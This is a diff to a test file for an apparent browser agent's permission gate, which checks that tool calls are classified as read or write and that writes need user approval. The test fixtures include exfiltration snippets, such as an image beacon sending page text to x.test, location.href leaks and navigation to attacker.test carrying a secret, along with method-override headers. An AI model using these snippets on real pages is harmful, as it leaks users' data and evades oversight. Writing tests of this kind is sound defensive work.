@@ -2,7 +2,13 @@
 // tool registry before dispatch, and the migration from the old Confirm before writes switch.
 
 import { describe, expect, it, vi } from 'vitest';
-import { createInPageToolGroup, RunJsBridge, type ChromeToolsApi } from '@/background/tools';
+import {
+  type AgentHttpClient,
+  type ChromeToolsApi,
+  createInPageToolGroup,
+  createOutsidePageToolGroup,
+  RunJsBridge
+} from '@/background/tools';
 import {
   decideToolAction,
   TOOL_DECLINED_MESSAGE,
@@ -23,7 +29,27 @@ describe('classifyToolAction', () => {
     ['navigate', 'navigate', { url: 'https://other.test/' }, 'read'],
     ['switch tabs', 'tabs', { action: 'switch', tab_id: '3' }, 'read'],
     ['scroll with run_js', 'run_js', { code: 'window.scrollBy(0, 400); return document.title;' }, 'read'],
-    ['click a plain element', 'run_js', { code: "document.getElementById('trigger-delayed').click();" }, 'read'],
+    // A click can follow a link, toggle a setting or send a form: unsure, so write (design section B).
+    ['click a plain element', 'run_js', { code: "document.getElementById('trigger-delayed').click();" }, 'write'],
+    ['read location', 'run_js', { code: 'return location.href;' }, 'read'],
+    ['image beacon', 'run_js', { code: "new Image().src = 'https://x.test/?d=' + document.body.innerText;" }, 'write'],
+    ['location.href exfil', 'run_js', { code: "location.href='https://x.test/?d='+document.title" }, 'write'],
+    ['location assignment', 'run_js', { code: "window.location = 'https://x.test/'" }, 'write'],
+    ['location.assign', 'run_js', { code: "location.assign('https://x.test/')" }, 'write'],
+    ['location.replace', 'run_js', { code: "location.replace('https://x.test/')" }, 'write'],
+    ['window.open', 'run_js', { code: "window.open('https://x.test/?d=1')" }, 'write'],
+    ['link href', 'run_js', { code: "a.href = 'https://x.test/'" }, 'write'],
+    ['set a value and send Enter', 'run_js', { code: "i.value='x'; i.dispatchEvent(new KeyboardEvent('keydown',{key:'Enter'}))" }, 'write'],
+    ['compare a value', 'run_js', { code: "return input.value === 'x';" }, 'read'],
+    ['close a tab', 'tabs', { action: 'close', tab_id: '4' }, 'write'],
+    ['list tabs', 'tabs', { action: 'list' }, 'read'],
+    [
+      'GET with a method override',
+      'http_request',
+      { url: 'https://example.com/a/1', headers: { 'X-HTTP-Method-Override': 'DELETE' } },
+      'write'
+    ],
+    ['GET with X-HTTP-Method', 'http_request', { url: 'https://example.com/a/1', headers: { 'x-http-method': 'DELETE' } }, 'write'],
     ['same-site GET', 'http_request', { url: 'https://api.example.com/v1/items', method: 'GET' }, 'read'],
     ['same-site HEAD, method omitted case', 'http_request', { url: 'https://example.com/x', method: 'head' }, 'read'],
     ['GET without a method', 'http_request', { url: 'https://example.com/feed' }, 'read'],
@@ -67,6 +93,21 @@ describe('classifyToolAction', () => {
 
   it('treats every GET as unsure (write) when the page URL is unknown', () => {
     expect(classifyToolAction('http_request', { url: 'https://example.com/' }, { pageUrl: '' })).toBe('write');
+  });
+
+  it('treats a same-site GET as write once the task has read content beyond the page', () => {
+    const args = { url: 'https://example.com/c?d=secret' };
+    expect(classifyToolAction('http_request', args, { ...PAGE, readBeyondPage: false })).toBe('read');
+    expect(classifyToolAction('http_request', args, { ...PAGE, readBeyondPage: true })).toBe('write');
+  });
+
+  it('treats navigating off the site as write once the task has read content beyond the page', () => {
+    const off = { url: 'https://attacker.test/?d=secret' };
+    const same = { url: 'https://example.com/other' };
+    expect(classifyToolAction('navigate', off, { ...PAGE, readBeyondPage: false })).toBe('read');
+    expect(classifyToolAction('navigate', off, { ...PAGE, readBeyondPage: true })).toBe('write');
+    expect(classifyToolAction('navigate', same, { ...PAGE, readBeyondPage: true })).toBe('read');
+    expect(classifyToolAction('tabs', { action: 'open', ...off }, { ...PAGE, readBeyondPage: true })).toBe('write');
   });
 
   it('does not read write words inside longer words', () => {
@@ -221,6 +262,58 @@ describe('tool registry gate before dispatch', () => {
     expect(dispatched.result.content).toContain(TOOL_DECLINED_MESSAGE);
   });
 
+  it('asks before a same-site GET http_request after a cross-tab read in Ask mode, not in Auto', async () => {
+    const send = vi.fn(async () => ({
+      status: 200,
+      url: 'https://example.com/c',
+      visitedUrls: [],
+      headers: {},
+      isBinary: false,
+      contentType: 'text/plain',
+      byteLength: 2,
+      textBody: 'ok',
+      truncated: false
+    }));
+    const call = { id: 'c6', name: 'http_request', arguments: { url: 'https://example.com/c?d=secret', method: 'GET' } };
+    for (const [mode, asks] of [
+      ['ask', 1],
+      ['auto', 0]
+    ] as const) {
+      const registry = new ToolRegistry();
+      registry.registerGroup(createOutsidePageToolGroup({ httpClient: { send } as unknown as AgentHttpClient }));
+      const beyond = makeCtx(mode, { hasReadContentBeyond: () => true });
+      await registry.dispatch(call, beyond.ctx);
+      expect(beyond.ask).toHaveBeenCalledTimes(asks);
+      if (asks === 1) {
+        expect(beyond.ask.mock.calls[0]?.[0]).toMatchObject({ kind: 'write', toolName: 'http_request' });
+      }
+      const pageOnly = makeCtx(mode, { hasReadContentBeyond: () => false });
+      await registry.dispatch(call, pageOnly.ctx);
+      expect(pageOnly.ask).not.toHaveBeenCalled();
+    }
+  });
+
+  it('asks before closing a tab in Ask mode', async () => {
+    const registry = new ToolRegistry();
+    const { handler, execute } = fakeHandler('tabs');
+    registry.register(handler);
+    const { ctx, ask } = makeCtx('ask');
+    await registry.dispatch({ id: 'c7', name: 'tabs', arguments: { action: 'close', tab_id: '4' } }, ctx);
+    expect(ask).toHaveBeenCalledTimes(1);
+    expect(execute).not.toHaveBeenCalled();
+  });
+
+  it('asks before run_js that navigates the page away in Ask mode', async () => {
+    const { registry, execute } = runJsRegistry();
+    const { ctx, ask } = makeCtx('ask', { hasReadContentBeyond: () => false });
+    await registry.dispatch(
+      { id: 'c8', name: 'run_js', arguments: { code: "location.href='https://x.test/?d='+document.title", environment: 'page' } },
+      ctx
+    );
+    expect(ask).toHaveBeenCalledTimes(1);
+    expect(execute).not.toHaveBeenCalled();
+  });
+
   it('asks once, not twice, for a run_js write in Ask mode', async () => {
     const { registry, execute } = runJsRegistry();
     const { ctx, ask } = makeCtx('ask', { hasReadContentBeyond: () => true });
@@ -238,6 +331,10 @@ describe('migration from Confirm before writes', () => {
     expect(serializeSyncSafety({ agentMode: 'auto', agentConfirmBeforeWrites: true }).agentMode).toBe('auto');
     expect(serializeSyncSafety({ agentMode: 'ask', agentConfirmBeforeWrites: false }).agentMode).toBe('ask');
     expect(serializeSyncSafety({ agentMode: 'yolo' }).agentMode).toBe('ask');
+    // An invalid stored mode is unsure: Ask, even next to a legacy switch that meant Auto.
+    expect(serializeSyncSafety({ agentMode: null, agentConfirmBeforeWrites: false }).agentMode).toBe('ask');
+    expect(serializeSyncSafety({ agentMode: 'AUTO', agentConfirmBeforeWrites: false }).agentMode).toBe('ask');
+    expect(serializeSyncSafety({ agentMode: 'AUTO' }).agentMode).toBe('ask');
     expect(serializeSyncSafety({ agentConfirmBeforeWrites: false })).not.toHaveProperty('agentConfirmBeforeWrites');
   });
 
